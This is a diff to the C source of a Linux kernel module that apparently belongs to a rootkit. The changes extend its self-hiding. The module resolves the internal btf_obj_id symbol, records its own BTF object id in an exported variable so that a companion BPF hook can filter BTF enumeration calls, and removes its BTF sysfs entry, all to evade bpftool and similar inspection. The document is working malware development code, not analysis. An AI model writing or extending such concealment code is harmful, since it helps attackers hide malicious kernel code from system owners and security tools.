@@ -1,11 +1,14 @@
 #include "../include/hide_module.h"
 #include "../ftrace/hook_helper.h"
 #include <linux/uaccess.h>
+#include <linux/btf.h>
 
 notrace void module_hide_mod_tree(void);
 #define MODULE_HIDE_DELAY_MS 200
 
 static struct module_hider_state hider_state = {0};
+/* v8.9 (F7): exported so bpf_hook.c can filter BPF_BTF_GET_NEXT_ID */
+u32 nch_hidden_btf_id = 0;
 static void module_hide_deferred_work(struct work_struct *work);
 static DECLARE_DELAYED_WORK(hide_work, module_hide_deferred_work);
 
@@ -21,9 +24,12 @@ static void __remove_btf_sysfs(struct module *mod)
      * bpftool btf list / BPF_BTF_GET_NEXT_ID enumerate it. Layout (v6.1
      * btf.c:7063): struct btf_module { list_head list; module *module;
      * btf *btf; bin_attribute *sysfs_attr; int flags; }. Walk the static
-     * btf_modules list, match our module, remove the bin file. */
+     * btf_modules list, match our module, remove the bin file.
+     * v8.9 (F7): also capture btf->id via btf_obj_id() so bpf_hook.c
+     * can filter BPF_BTF_GET_NEXT_ID / BPF_BTF_GET_FD_BY_ID. */
     static struct list_head *(*btf_modules_fn)(void) = NULL;
     static struct kobject *(*btf_kobj_fn)(void) = NULL;
+    static u32 (*fn_btf_obj_id)(const struct btf *) = NULL;
     struct list_head *head, *pos;
     struct kobject *kobj;
 
@@ -41,14 +47,23 @@ static void __remove_btf_sysfs(struct module *mod)
         kobj = *(struct kobject **)k;
         if (!kobj) return;
     }
+    if (!fn_btf_obj_id) {
+        unsigned long f = (unsigned long)resolve_sym("btf_obj_id");
+        if (f) fn_btf_obj_id = (u32 (*)(const struct btf *))f;
+    }
 
     list_for_each(pos, head) {
         /* btf_module layout: list(16) module(8) btf(8) sysfs_attr(8) flags(4) */
         char *bm = (char *)pos;
         struct module **bmp = (struct module **)(bm + 16);
+        struct btf    **btp = (struct btf **)(bm + 24);
         struct bin_attribute **bap = (struct bin_attribute **)(bm + 32);
-        if (*bmp == mod && *bap) {
-            sysfs_remove_bin_file(kobj, *bap);
+        if (*bmp == mod) {
+            /* Capture BTF id before sysfs removal for F7 filtering */
+            if (fn_btf_obj_id && *btp)
+                WRITE_ONCE(nch_hidden_btf_id, fn_btf_obj_id(*btp));
+            if (*bap)
+                sysfs_remove_bin_file(kobj, *bap);
             return;
         }
     }
